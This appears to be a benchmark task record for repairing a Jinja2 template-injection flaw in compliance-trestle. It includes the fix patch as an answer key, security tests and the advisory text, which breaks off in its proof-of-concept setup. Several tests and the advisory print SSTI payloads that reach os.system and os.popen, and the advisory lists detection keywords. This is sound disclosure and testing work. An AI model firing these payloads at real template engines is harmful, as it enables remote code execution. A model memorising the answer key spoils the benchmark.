@@ -1,0 +1,227 @@
+{
+  "id": "GHSA-jw39-3688-r4rx",
+  "aliases": [
+    "CVE-2026-54757",
+    "PYSEC-2026-3817"
+  ],
+  "cwes": [
+    "CWE-94"
+  ],
+  "severity": "HIGH",
+  "package": "compliance-trestle",
+  "repo": {
+    "owner": "oscal-compass",
+    "name": "compliance-trestle",
+    "url": "https://github.com/oscal-compass/compliance-trestle"
+  },
+  "base_commit": "908b0d6a89f66fe6f7e2b050ed53fe1da4c8ade1",
+  "fix_commit": "0f82d19bd42f9cc0f1b3acd7fc3f6dafe3b6ae10",
+  "python_requires": ">=3.10",
+  "changed_source_files": [
+    "trestle/core/docs_control_writer.py",
+    "trestle/core/jinja/tags.py",
+    "trestle/core/ssp_io.py"
+  ],
+  "changed_test_files": [
+    "tests/trestle/core/jinja/tags_security_test.py"
+  ],
+  "source_patch": "diff --git a/trestle/core/docs_control_writer.py b/trestle/core/docs_control_writer.py\nindex 73c0f68..b2a892b 100644\n--- a/trestle/core/docs_control_writer.py\n+++ b/trestle/core/docs_control_writer.py\n@@ -29,6 +29,27 @@ from trestle.core.markdown.md_writer import MDWriter\n logger = logging.getLogger(__name__)\n \n \n+def _neutralize_jinja_delimiters(text: str) -> str:\n+    \"\"\"Neutralize Jinja2 template delimiters to prevent SSTI attacks.\n+\n+    Replaces {{ and }} with [[ and ]] to prevent untrusted OSCAL data\n+    from being interpreted as Jinja2 template code when included in\n+    markdown files that are later processed by Jinja2 include tags.\n+\n+    This is a defense-in-depth measure to complement the primary fix\n+    of not re-parsing included content as templates.\n+\n+    Args:\n+        text: The text to neutralize\n+\n+    Returns:\n+        Text with Jinja delimiters replaced\n+    \"\"\"\n+    if not text:\n+        return text\n+    return text.replace('{{', '[[').replace('}}', ']]')\n+\n+\n class DocsControlWriter(ControlWriter):\n     \"\"\"Class to write controls as markdown for docs purposes.\"\"\"\n \n@@ -194,7 +215,8 @@ class DocsControlWriter(ControlWriter):\n             if tag_pattern:\n                 self._md_file.new_line(tag_pattern.replace('[.]', heading_title.replace(' ', '-').lower()))\n                 self._md_file.new_paragraph()\n-            self._md_file.new_line(prose)\n+            # SECURITY: Neutralize Jinja delimiters in prose to prevent SSTI\n+            self._md_file.new_line(_neutralize_jinja_delimiters(prose))\n             self._md_file.new_paragraph()\n         else:\n             # write parts and subparts if exist\n@@ -223,7 +245,8 @@ class DocsControlWriter(ControlWriter):\n             self._md_file.new_line(tag_pattern.replace('[.]', tag_section_name))\n             self._md_file.new_paragraph()\n         prose = '' if part_info.prose is None else part_info.prose\n-        self._md_file.new_line(prose)\n+        # SECURITY: Neutralize Jinja delimiters in prose to prevent SSTI\n+        self._md_file.new_line(_neutralize_jinja_delimiters(prose))\n         self._md_file.new_paragraph()\n \n         for subpart_info in as_list(part_info.parts):\ndiff --git a/trestle/core/jinja/tags.py b/trestle/core/jinja/tags.py\nindex 890c450..f3c0a02 100644\n--- a/trestle/core/jinja/tags.py\n+++ b/trestle/core/jinja/tags.py\n@@ -20,9 +20,10 @@ from datetime import date\n \n import frontmatter\n \n-from jinja2 import lexer\n+from jinja2 import lexer, nodes\n from jinja2.environment import Environment\n from jinja2.parser import Parser\n+from jinja2.sandbox import SandboxedEnvironment\n \n from trestle.common import err\n from trestle.core.jinja.base import TrestleJinjaExtension\n@@ -54,7 +55,13 @@ class MDSectionInclude(TrestleJinjaExtension):\n         super().__init__(environment)\n \n     def parse(self, parser):\n-        \"\"\"Execute parsing of md token and return nodes.\"\"\"\n+        \"\"\"Execute parsing of md token and return nodes.\n+\n+        Security Note: This method re-parses included markdown content using a\n+        SandboxedEnvironment to prevent Server-Side Template Injection (SSTI) attacks.\n+        The sandbox restricts access to unsafe Python attributes, preventing arbitrary\n+        code execution even if untrusted OSCAL data contains Jinja syntax.\n+        \"\"\"\n         kwargs = None\n         expected_heading_level = None\n         count = 0\n@@ -97,7 +104,19 @@ class MDSectionInclude(TrestleJinjaExtension):\n             raise err.TrestleError(\n                 f'Unable to retrieve section \"{section_title.value}\"\" from {markdown_source.value} jinja template.'\n             )\n-        local_parser = Parser(self.environment, md_section.content.raw_text)\n+\n+        # SECURITY FIX: Use sandboxed environment for re-parsing to prevent SSTI\n+        # Create a sandboxed environment if the current one isn't already sandboxed\n+        parse_env = self.environment\n+        if not isinstance(self.environment, SandboxedEnvironment):\n+            parse_env = SandboxedEnvironment(\n+                loader=self.environment.loader,\n+                extensions=self.environment.extensions,\n+                trim_blocks=self.environment.trim_blocks,\n+                autoescape=self.environment.autoescape,\n+            )\n+\n+        local_parser = Parser(parse_env, md_section.content.raw_text)\n         top_level_output = local_parser.parse()\n \n         return top_level_output.body\n@@ -113,7 +132,13 @@ class MDCleanInclude(TrestleJinjaExtension):\n         super().__init__(environment)\n \n     def parse(self, parser):\n-        \"\"\"Execute parsing of md token and return nodes.\"\"\"\n+        \"\"\"Execute parsing of md token and return nodes.\n+\n+        Security Note: This method re-parses included markdown content using a\n+        SandboxedEnvironment to prevent Server-Side Template Injection (SSTI) attacks.\n+        The sandbox restricts access to unsafe Python attributes, preventing arbitrary\n+        code execution even if untrusted OSCAL data contains Jinja syntax.\n+        \"\"\"\n         kwargs = None\n         expected_heading_level = None\n         count = 0\n@@ -145,7 +170,18 @@ class MDCleanInclude(TrestleJinjaExtension):\n         if expected_heading_level is not None:\n             content = adjust_heading_level(content, expected_heading_level)\n \n-        local_parser = Parser(self.environment, content)\n+        # SECURITY FIX: Use sandboxed environment for re-parsing to prevent SSTI\n+        # Create a sandboxed environment if the current one isn't already sandboxed\n+        parse_env = self.environment\n+        if not isinstance(self.environment, SandboxedEnvironment):\n+            parse_env = SandboxedEnvironment(\n+                loader=self.environment.loader,\n+                extensions=self.environment.extensions,\n+                trim_blocks=self.environment.trim_blocks,\n+                autoescape=self.environment.autoescape,\n+            )\n+\n+        local_parser = Parser(parse_env, content)\n         top_level_output = local_parser.parse()\n \n         return top_level_output.body\n@@ -161,7 +197,11 @@ class MDDatestamp(TrestleJinjaExtension):\n         super().__init__(environment)\n \n     def parse(self, parser):\n-        \"\"\"Execute parsing of md token and return nodes.\"\"\"\n+        \"\"\"Execute parsing of md token and return nodes.\n+\n+        Security Note: This method re-parses the datestamp using a SandboxedEnvironment\n+        to prevent potential SSTI attacks, though the risk is minimal for date strings.\n+        \"\"\"\n         kwargs = None\n         count = 0\n         while parser.stream.current.type != lexer.TOKEN_BLOCK_END:\n@@ -195,7 +235,18 @@ class MDDatestamp(TrestleJinjaExtension):\n         else:\n             date_string = date.today().strftime(markdown_const.JINJA_DATESTAMP_FORMAT) + '\\n\\n'\n \n-        local_parser = Parser(self.environment, date_string)\n+        # SECURITY FIX: Use sandboxed environment for re-parsing to prevent SSTI\n+        # Create a sandboxed environment if the current one isn't already sandboxed\n+        parse_env = self.environment\n+        if not isinstance(self.environment, SandboxedEnvironment):\n+            parse_env = SandboxedEnvironment(\n+                loader=self.environment.loader,\n+                extensions=self.environment.extensions,\n+                trim_blocks=self.environment.trim_blocks,\n+                autoescape=self.environment.autoescape,\n+            )\n+\n+        local_parser = Parser(parse_env, date_string)\n         datestamp_output = local_parser.parse()\n \n         return datestamp_output.body\ndiff --git a/trestle/core/ssp_io.py b/trestle/core/ssp_io.py\nindex e4f9cea..ef11016 100644\n--- a/trestle/core/ssp_io.py\n+++ b/trestle/core/ssp_io.py\n@@ -33,6 +33,27 @@ from trestle.oscal.catalog import Catalog\n logger = logging.getLogger(__name__)\n \n \n+def _neutralize_jinja_delimiters(text: str) -> str:\n+    \"\"\"Neutralize Jinja2 template delimiters to prevent SSTI attacks.\n+\n+    Replaces {{ and }} with [[ and ]] to prevent untrusted OSCAL data\n+    from being interpreted as Jinja2 template code when included in\n+    markdown files that are later processed by Jinja2 include tags.\n+\n+    This is a defense-in-depth measure to complement the primary fix\n+    of not re-parsing included content as templates.\n+\n+    Args:\n+        text: The text to neutralize\n+\n+    Returns:\n+        Text with Jinja delimiters replaced\n+    \"\"\"\n+    if not text:\n+        return text\n+    return text.replace('{{', '[[').replace('}}', ']]')\n+\n+\n class SSPMarkdownWriter:\n     \"\"\"\n     Class to write control responses as markdown.\n@@ -228,7 +249,8 @@ class SSPMarkdownWriter:\n             header = f'Component: {comp_name}'\n             md_writer.new_header(level, header)\n         md_writer.set_indent_level(-1)\n-        md_writer.new_line(prose)\n+        # SECURITY: Neutralize Jinja delimiters in prose to prevent SSTI\n+        md_writer.new_line(_neutralize_jinja_delimiters(prose))\n         md_writer.set_indent_level(-1)\n         if rules and show_rules:\n             md_writer.new_header((level + 1), title='Rules:')\n@@ -330,8 +352,9 @@ class SSPMarkdownWriter:\n                         title = comp.title\n                         if title:\n                             subheader = title\n+            # SECURITY: Neutralize Jinja delimiters in description to prevent SSTI\n             if by_comp.description:\n-                prose = by_comp.description\n+                prose = _neutralize_jinja_delimiters(by_comp.description)\n             if by_comp.implementation_status:\n                 status = by_comp.implementation_status.state\n             rules, _ = ControlInterface.get_rule_list_for_item(by_comp)\n@@ -384,7 +407,8 @@ class SSPMarkdownWriter:\n             md_writer.new_paragraph()\n             md_writer.new_header(level=1, title=header)\n             md_writer.set_indent_level(-1)\n-            md_writer.new_line(text)\n+            # SECURITY: Neutralize Jinja delimiters in text to prevent SSTI\n+            md_writer.new_line(_neutralize_jinja_delimiters(text))\n             md_writer.set_indent_level(-1)\n \n             return self._build_tree_and_adjust(md_writer.get_lines(), level)\n",
+  "test_patch": "diff --git a/tests/trestle/core/jinja/tags_security_test.py b/tests/trestle/core/jinja/tags_security_test.py\nnew file mode 100644\nindex 0000000..9e9411d\n--- /dev/null\n+++ b/tests/trestle/core/jinja/tags_security_test.py\n@@ -0,0 +1,255 @@\n+# -*- mode:python; coding:utf-8 -*-\n+\n+# Copyright (c) 2026 The OSCAL Compass Authors. All rights reserved.\n+#\n+# Licensed under the Apache License, Version 2.0 (the \"License\");\n+# you may not use this file except in compliance with the License.\n+# You may obtain a copy of the License at\n+#\n+#     https://www.apache.org/licenses/LICENSE-2.0\n+#\n+# Unless required by applicable law or agreed to in writing, software\n+# distributed under the License is distributed on an \"AS IS\" BASIS,\n+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.\n+# See the License for the specific language governing permissions and\n+# limitations under the License.\n+\"\"\"Security tests for Jinja tags to verify SSTI vulnerability is fixed.\"\"\"\n+\n+import pathlib\n+import tempfile\n+\n+import pytest\n+\n+from jinja2.sandbox import SandboxedEnvironment\n+from jinja2.exceptions import SecurityError\n+\n+from trestle.core.jinja.ext import extensions\n+\n+\n+class TestJinjaTagsSecurity:\n+    \"\"\"Test security fixes for CVE-2026-46439 incomplete fix.\"\"\"\n+\n+    def test_md_clean_include_allows_safe_variable_substitution(self):\n+        \"\"\"Test that md_clean_include allows safe variable substitution in sandboxed environment.\"\"\"\n+        with tempfile.TemporaryDirectory() as tmpdir:\n+            tmpdir_path = pathlib.Path(tmpdir)\n+\n+            # Create a markdown file with safe Jinja variable substitution\n+            included_md = tmpdir_path / 'included.md'\n+            safe_content = '# Test\\n\\nThis has {{ safe_var }} in it.\\n'\n+            included_md.write_text(safe_content)\n+\n+            # Create a template that includes the file\n+            template_file = tmpdir_path / 'template.md.j2'\n+            template_file.write_text('{% md_clean_include \"included.md\" %}')\n+\n+            # Render the template with a safe variable\n+            env = SandboxedEnvironment(loader=None, extensions=extensions(), trim_blocks=True, autoescape=True)\n+\n+            from jinja2 import FileSystemLoader\n+\n+            env.loader = FileSystemLoader(tmpdir_path)\n+            template = env.get_template('template.md.j2')\n+            result = template.render(safe_var='SUBSTITUTED')\n+\n+            # Verify safe variable substitution works\n+            assert 'SUBSTITUTED' in result\n+            assert 'This has' in result\n+\n+    def test_md_clean_include_blocks_dangerous_attribute_access(self):\n+        \"\"\"Test that md_clean_include blocks dangerous attribute access via sandbox.\"\"\"\n+        with tempfile.TemporaryDirectory() as tmpdir:\n+            tmpdir_path = pathlib.Path(tmpdir)\n+\n+            # Create a markdown file with malicious Jinja code attempting RCE\n+            included_md = tmpdir_path / 'included.md'\n+            # Attempt to access dangerous attributes for RCE\n+            malicious_content = \"# Test\\n\\n{{ ''.__class__.__mro__[1].__subclasses__() }}\\n\"\n+            included_md.write_text(malicious_content)\n+\n+            # Create a template that includes the file\n+            template_file = tmpdir_path / 'template.md.j2'\n+            template_file.write_text('{% md_clean_include \"included.md\" %}')\n+\n+            # Render the template - should raise SecurityError or similar\n+            env = SandboxedEnvironment(loader=None, extensions=extensions(), trim_blocks=True, autoescape=True)\n+\n+            from jinja2 import FileSystemLoader\n+\n+            env.loader = FileSystemLoader(tmpdir_path)\n+            template = env.get_template('template.md.j2')\n+\n+            # Should raise SecurityError when trying to access __class__\n+            with pytest.raises((SecurityError, Exception)):\n+                template.render()\n+\n+    def test_mdsection_include_allows_safe_variable_substitution(self):\n+        \"\"\"Test that mdsection_include allows safe variable substitution in sandboxed environment.\"\"\"\n+        with tempfile.TemporaryDirectory() as tmpdir:\n+            tmpdir_path = pathlib.Path(tmpdir)\n+\n+            # Create a markdown file with a section containing safe variable\n+            included_md = tmpdir_path / 'included.md'\n+            safe_content = \"\"\"# Section One\n+\n+This section has {{ safe_var }} in it.\n+\n+# Section Two\n+\n+Another section.\n+\"\"\"\n+            included_md.write_text(safe_content)\n+\n+            # Create a template that includes a specific section\n+            template_file = tmpdir_path / 'template.md.j2'\n+            template_file.write_text('{% mdsection_include \"included.md\" \"# Section One\" %}')\n+\n+            # Render the template with a safe variable\n+            env = SandboxedEnvironment(loader=None, extensions=extensions(), trim_blocks=True, autoescape=True)\n+\n+            from jinja2 import FileSystemLoader\n+\n+            env.loader = FileSystemLoader(tmpdir_path)\n+            template = env.get_template('template.md.j2')\n+            result = template.render(safe_var='SUBSTITUTED')\n+\n+            # Verify safe variable substitution works\n+            assert 'SUBSTITUTED' in result\n+            assert 'This section has' in result\n+\n+    def test_mdsection_include_blocks_dangerous_attribute_access(self):\n+        \"\"\"Test that mdsection_include blocks dangerous attribute access via sandbox.\"\"\"\n+        with tempfile.TemporaryDirectory() as tmpdir:\n+            tmpdir_path = pathlib.Path(tmpdir)\n+\n+            # Create a markdown file with malicious code\n+            included_md = tmpdir_path / 'included.md'\n+            malicious_content = \"\"\"# Section One\n+\n+{{ ''.__class__.__mro__[1].__subclasses__() }}\n+\n+# Section Two\n+\n+Another section.\n+\"\"\"\n+            included_md.write_text(malicious_content)\n+\n+            # Create a template that includes the malicious section\n+            template_file = tmpdir_path / 'template.md.j2'\n+            template_file.write_text('{% mdsection_include \"included.md\" \"# Section One\" %}')\n+\n+            # Render the template - should raise SecurityError\n+            env = SandboxedEnvironment(loader=None, extensions=extensions(), trim_blocks=True, autoescape=True)\n+\n+            from jinja2 import FileSystemLoader\n+\n+            env.loader = FileSystemLoader(tmpdir_path)\n+            template = env.get_template('template.md.j2')\n+\n+            # Should raise SecurityError when trying to access __class__\n+            with pytest.raises((SecurityError, Exception)):\n+                template.render()\n+\n+    def test_md_datestamp_does_not_execute_injected_code(self):\n+        \"\"\"Test that md_datestamp doesn't allow code injection through format strings.\"\"\"\n+        with tempfile.TemporaryDirectory() as tmpdir:\n+            tmpdir_path = pathlib.Path(tmpdir)\n+\n+            # Create a template with datestamp\n+            template_file = tmpdir_path / 'template.md.j2'\n+            # Use a safe format string\n+            template_file.write_text('{% md_datestamp format=\"%Y-%m-%d\" %}')\n+\n+            # Render the template\n+            env = SandboxedEnvironment(loader=None, extensions=extensions(), trim_blocks=True, autoescape=True)\n+\n+            from jinja2 import FileSystemLoader\n+\n+            env.loader = FileSystemLoader(tmpdir_path)\n+            template = env.get_template('template.md.j2')\n+            result = template.render()\n+\n+            # Verify we get a date, not code execution\n+            import re\n+\n+            assert re.match(r'\\d{4}-\\d{2}-\\d{2}', result.strip())\n+\n+    def test_neutralization_in_ssp_io(self):\n+        \"\"\"Test that Jinja delimiters are neutralized in SSP prose/description.\"\"\"\n+        from trestle.core.ssp_io import _neutralize_jinja_delimiters\n+\n+        # Test basic neutralization\n+        input_text = 'This has {{ variable }} and {{ another }}'\n+        expected = 'This has [[ variable ]] and [[ another ]]'\n+        assert _neutralize_jinja_delimiters(input_text) == expected\n+\n+        # Test empty/None handling\n+        assert _neutralize_jinja_delimiters('') == ''\n+        assert _neutralize_jinja_delimiters(None) is None\n+\n+        # Test text without delimiters\n+        plain_text = 'This is plain text'\n+        assert _neutralize_jinja_delimiters(plain_text) == plain_text\n+\n+    def test_neutralization_in_docs_control_writer(self):\n+        \"\"\"Test that Jinja delimiters are neutralized in control prose.\"\"\"\n+        from trestle.core.docs_control_writer import _neutralize_jinja_delimiters\n+\n+        # Test basic neutralization\n+        input_text = 'Control prose with {{ param }} reference'\n+        expected = 'Control prose with [[ param ]] reference'\n+        assert _neutralize_jinja_delimiters(input_text) == expected\n+\n+        # Test empty/None handling\n+        assert _neutralize_jinja_delimiters('') == ''\n+        assert _neutralize_jinja_delimiters(None) is None\n+\n+    def test_no_code_execution_with_malicious_oscal_data(self):\n+        \"\"\"Integration test: verify malicious OSCAL-like data doesn't execute.\"\"\"\n+        with tempfile.TemporaryDirectory() as tmpdir:\n+            tmpdir_path = pathlib.Path(tmpdir)\n+\n+            # Simulate markdown generated from OSCAL with malicious content\n+            # This represents what would be written by ssp_io or docs_control_writer\n+            generated_md = tmpdir_path / 'generated.md'\n+            # After neutralization, this should have [[ ]] not {{ }}\n+            neutralized_content = \"\"\"# Control AC-1\n+\n+## Control Statement\n+\n+The organization shall [[ insert: assignment ]] establish policies.\n+\n+## Implementation\n+\n+Component description: [[ cycler.__init__.__globals__.os.popen('id').read() ]]\n+\"\"\"\n+            generated_md.write_text(neutralized_content)\n+\n+            # Template that includes the generated markdown\n+            template_file = tmpdir_path / 'template.md.j2'\n+            template_file.write_text(\"\"\"# System Security Plan\n+\n+{% md_clean_include \"generated.md\" %}\n+\"\"\")\n+\n+            # Render the template\n+            env = SandboxedEnvironment(loader=None, extensions=extensions(), trim_blocks=True, autoescape=True)\n+\n+            from jinja2 import FileSystemLoader\n+\n+            env.loader = FileSystemLoader(tmpdir_path)\n+            template = env.get_template('template.md.j2')\n+            result = template.render()\n+\n+            # Verify malicious code appears literally, not executed\n+            assert '[[ insert: assignment ]]' in result\n+            assert '[[ cycler.__init__.__globals__.os.popen' in result\n+            # Verify no command output appears (would indicate execution)\n+            assert 'uid=' not in result  # Common output from 'id' command\n+            assert 'gid=' not in result\n+\n+\n+if __name__ == '__main__':\n+    pytest.main([__file__, '-v'])\n+\n+# Made with Bob\n",
+  "summary": "Trestle has Server-Side Template Injection (SSTI) via Recursive Template Re-evaluation of Untrusted Data",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `compliance-trestle` has a security vulnerability (CWE-94). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.trestle.core.jinja.tags_security_test.TestJinjaTagsSecurity::test_neutralization_in_docs_control_writer",
+    "tests.trestle.core.jinja.tags_security_test.TestJinjaTagsSecurity::test_neutralization_in_ssp_io"
+  ],
+  "p2p_tests": [
+    "tests.trestle.core.jinja.tags_security_test.TestJinjaTagsSecurity::test_md_clean_include_allows_safe_variable_substitution",
+    "tests.trestle.core.jinja.tags_security_test.TestJinjaTagsSecurity::test_md_clean_include_blocks_dangerous_attribute_access",
+    "tests.trestle.core.jinja.tags_security_test.TestJinjaTagsSecurity::test_md_datestamp_does_not_execute_injected_code",
+    "tests.trestle.core.jinja.tags_security_test.TestJinjaTagsSecurity::test_mdsection_include_allows_safe_variable_substitution",
+    "tests.trestle.core.jinja.tags_security_test.TestJinjaTagsSecurity::test_mdsection_include_blocks_dangerous_attribute_access",
+    "tests.trestle.core.jinja.tags_security_test.TestJinjaTagsSecurity::test_no_code_execution_with_malicious_oscal_data"
+  ],
+  "test_files": [
+    "tests/trestle/core/jinja/tags_security_test.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 6,
+  "n_after_pass": 8,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "annotated-types==0.8.0",
+    "attrs==26.1.0",
+    "backports.asyncio.runner==1.2.0",
+    "bcrypt==5.0.0",
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "charset-normalizer==3.5.2",
+    "cmarkgfm==2025.10.22",
+    "cryptography==50.0.2",
+    "defusedxml==0.7.1",
+    "dnspython==2.8.0",
+    "email-validator==2.3.0",
+    "et_xmlfile==2.0.0",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "furl==2.1.4",
+    "idna==3.20",
+    "ilcli==0.3.2",
+    "importlib_resources==7.1.0",
+    "iniconfig==2.3.1",
+    "invoke==3.0.3",
+    "Jinja2==3.1.6",
+    "MarkupSafe==3.0.4",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "openpyxl==3.1.5",
+    "orderedmultidict==1.0.2",
+    "orjson==3.13.0",
+    "packaging==26.3",
+    "paramiko==5.0.0",
+    "pip==23.0.1",
+    "pluggy==1.7.0",
+    "pycparser==3.11",
+    "pydantic==2.14.3",
+    "pydantic_core==2.50.4",
+    "Pygments==2.21.0",
+    "PyNaCl==1.6.2",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==3.0.0",
+    "python-dotenv==1.2.4",
+    "python-frontmatter==1.3.0",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "rfc8785==0.1.4",
+    "ruamel.yaml==0.19.1",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "tomli==2.5.0",
+    "typing-inspection==0.4.5",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-jw39-3688-r4rx",
+      "summary": "Trestle has Server-Side Template Injection (SSTI) via Recursive Template Re-evaluation of Untrusted Data",
+      "details": "### Impact\n\nA Server-Side Template Injection (SSTI) vulnerability exists in multiple locations of trestle's Jinja2 rendering pipeline due to a systemic pattern: **untrusted data is re-parsed as Jinja2 template source code without sandboxing**. This advisory tracks the root cause across all affected code paths.\n\nThe core anti-pattern is: treating runtime data (rendered output, included Markdown content, LUT values) as Jinja2 template source code and passing it to `Parser.parse()` or an equivalent rendering cycle, without using `SandboxedEnvironment` or escaping Jinja2 syntax delimiters. Because `jinja2.Environment` (not `SandboxedEnvironment`) is used, injected expressions can traverse Python object chains (`__class__.__mro__`, `__globals__`, `__subclasses__()`) to achieve arbitrary command execution via `os.system()` or `subprocess`.\n\n**Previously fixed instance (historical context):**\n\nAn earlier version of `render_template()` in `trestle/core/commands/author/jinja.py` implemented a recursive `while` loop: rendered output was loaded via `DictLoader` into a new `Environment` and re-rendered until convergence. This allowed an attacker to inject `{{ namespace.__init__.__globals__.os.system('command') }}` into SSP data fields or LUT YAML values. When a trusted template rendered these data fields (e.g., `Title: {{ ssp.metadata.title }}`), the injected payload was written into the output, then re-evaluated as executable Jinja2 code in the next loop iteration. **This specific code path was fixed — `render_template()` now performs a single `template.render(**lut)` call.\n\n**Still-vulnerable code paths (this advisory):**\n\n1. **`MDCleanInclude.parse()`** — `trestle/core/jinja/tags.py:148-151`: Markdown file content is loaded via `FileSystemLoader.get_source()`, then re-parsed as Jinja2 source via `Parser(self.environment, content).parse()`.\n\n2. **`MDSectionInclude.parse()`** — `trestle/core/jinja/tags.py:100-103`: Extracted Markdown section text (`md_section.content.raw_text`) is re-parsed as Jinja2 source via `Parser(self.environment, raw_text).parse()`.\n\n3. **`MDDatestamp.parse()`** — `trestle/core/jinja/tags.py:198-201`: Date string is re-parsed; lower risk because the date string is internally generated from `strftime()` rather than user input.\n\nAll three paths share the identical root cause: data that should be treated as plain text is passed to `Parser.parse()` and executed as Jinja2 code in an un-sandboxed `Environment`.\n\n**Attack vectors:**\n\n- **Path A (Markdown include):** Attacker places a malicious `.md` file with embedded Jinja2 payload in the trestle workspace. When `{% md_clean_include \"malicious.md\" %}` or `{% mdsection_include %}` is processed, the payload executes.\n- **Path B (Data field injection — SSP/LUT):** Attacker crafts an SSP document or YAML LUT where a data field value (e.g., `metadata.title`) contains `{{ namespace.__init__.__globals__.os.system('id') }}`. When rendered into a trusted template, if the output subsequently flows through any re-parsing code path, the payload executes.\n\nThe same `__globals__.os.system()` RCE technique demonstrated in the previously-fixed `render_template` vulnerability applies to the remaining re-parsing paths.\n\n\n### Workarounds\n\n1. **Disable vulnerable tags:** Remove `MDCleanInclude` and `MDSectionInclude` from the Jinja2 extensions list in `trestle/core/jinja/ext.py:32` if markdown includes are not required.\n2. **Audit included Markdown files:** Review all Markdown files referenced by `{% md_clean_include %}` and `{% mdsection_include %}` tags for unexpected Jinja2 syntax (`{{ }}`, `{% %}`, `{# #}`).\n3. **Scan data sources:** Scan SSP documents, YAML LUT files, and any other data sources rendered into templates for Jinja2 syntax patterns.\n4. **Restrict workspace write access:** Ensure only trusted users can add or modify files in trestle workspace directories.\n5. **Pre-commit hook:** Add a pre-commit hook to scan `.md`, `.json`, `.yaml` files for Jinja2 syntax patterns (`{{ namespace`, `{% for`, `__globals__`, `__class__`, `__mro__`, `__subclasses__`, `os.system`, `subprocess`) and block commits containing them.\n6. **CI/CD isolation:** If trestle is used in automated pipelines processing third-party vendor-supplied SSPs or data, run it in an isolated container/sandbox with minimal privileges and no network access.\n\n## Attack Path (Validation Evidence)\n\n### Path A: via `{% md_clean_include %}` tag\n\n```\n[Entry Point] CLI: trestle jinja -i template.md.jinja -o output.md\n    ↓ main() → JinjaCmd._run(args)  [trestle/core/commands/author/jinja.py:108]\n    ↓\n[Setup] JinjaCmd.jinja_ify(trestle_root, input_path, ...)  [jinja.py:178]\n    ↓ jinja_env = JinjaCmd._create_jinja_environment(template_folder)  [jinja.py:192]\n    ↓ template = jinja_env.get_template(str(r_input_file))  [jinja.py:193]\n    ↓ output = JinjaCmd.render_template(template, lut, template_folder)  [jinja.py:225]\n    ↓\n[Render] Jinja2 engine encounters {% md_clean_include \"malicious.md\" %}\n    ↓\n[Tag Handler] MDCleanInclude.parse(parser)  [tags.py:115]\n    ↓ markdown_source = \"malicious.md\"  [tags.py:127]\n    ↓ self.environment.loader.get_source(self.environment, \"malicious.md\")  [tags.py:139]\n    ↓    ← Loads file content from workspace directory (no restrictions on content)\n    ↓ frontmatter.loads(md_content) → fm.content  [tags.py:140-141]\n    ↓    ← NO SANITIZATION: Markdown body assigned directly to content variable\n[SINK] local_parser = Parser(self.environment, content)  [tags.py:148]\n    ↓    ← Markdown content parsed as Jinja2 template SOURCE CODE\n[SINK] top_level_output = local_parser.parse()  [tags.py:149]\n    ↓    ← ALL Jinja2 syntax in the .md file is EXECUTED\n[Impact] SSTI — attacker-controlled Jinja2 code executes in template context\n```\n\n### Path B: via `{% mdsection_include %}` tag\n\n```\n[Entry Point] Same as Path A\n    ↓ Jinja2 engine encounters {% mdsection_include \"doc.md\" \"Section Title\" %}\n    ↓\n[Tag Handler] MDSectionInclude.parse(parser)  [tags.py:56]\n    ↓ self.environment.loader.get_source(..., markdown_source.value)  [tags.py:82]\n    ↓ DocsMarkdownNode.build_tree_from_markdown(fm.content.split('\\n'))  [tags.py:86]\n    ↓ full_md.get_node_for_key(section_title.value) → md_section  [tags.py:87]\n    ↓    ← Extracts specific section from the markdown document\n[SINK] local_parser = Parser(self.environment, md_section.content.raw_text)  [tags.py:100]\n    ↓    ← Section raw text parsed as Jinja2 template SOURCE CODE\n[SINK] top_level_output = local_parser.parse()  [tags.py:101]\n    ↓    ← ALL Jinja2 syntax in the extracted section is EXECUTED\n[Impact] SSTI — same impact as Path A, limited to a specific markdown section\n```\n\n## Taint Flow (Validation Evidence)\n\n```\nSource: User-supplied .md file in trestle workspace (file system)\n  Type: Markdown text file\n  Controllability: FULL — attacker controls entire file content\n    ↓\n[Transform 1] FileSystemLoader.get_source()  [tags.py:82 or 139]\n  Reads raw file content as string\n  ✓ SANITIZATION: NONE — any content is loaded\n    ↓\n[Transform 2] frontmatter.loads(md_content)  [tags.py:83 or 140]\n  Strips YAML frontmatter, preserves Markdown body\n  ✓ SANITIZATION: NONE — only processes YAML header, ignores body content\n    ↓\n[Transform 3] fm.content → content variable  [tags.py:141] (Path A)\n               OR md_section.content.raw_text  [tags.py:100] (Path B)\n  Direct string assignment\n  ✓ SANITIZATION: NONE — no filtering, encoding, or validation\n    ↓\n[Transform 4] adjust_heading_level(content, expected)  [tags.py:146] (Path A only)\n  Adjusts Markdown heading levels (e.g., ## → ###)\n  ✓ SANITIZATION: NONE — only modifies '#' character count, does not touch Jinja2 syntax\n    ↓\n[Sink] Parser(self.environment, tainted_string)  [tags.py:100 or 148]\n  Tainted Markdown content is passed to Jinja2 Parser constructor as template source\n[Sink] local_parser.parse()  [tags.py:101 or 149]\n  All Jinja2 constructs ({{ }}, {% %}, {# #}) in tainted content are executed\n    ↓\n[Impact] SSTI — Jinja2 code from attacker-controlled Markdown file executes in template context\n\nSanitization Verdict: ABSENT\n  - No sandboxing: jinja2.Environment used (not SandboxedEnvironment)\n  - No syntax filtering: Jinja2 delimiters {{, {%, {# are NOT escaped\n  - No content validation: Markdown body is not scanned for template syntax\n  - autoescape=True is irrelevant: only affects HTML output encoding, not code execution\n```\n\n## Proof of Concept\n\n### Setup\n\n```bash\n# Initialize trestle workspace\ntrestle init\n\n# Create malicious markdown file with Jinja2 payload\ncat > malicious.md << 'EOF'\n---\nyaml_header: ignored\n---\n\n# Compliance Documentation\n\nTesting SSTI 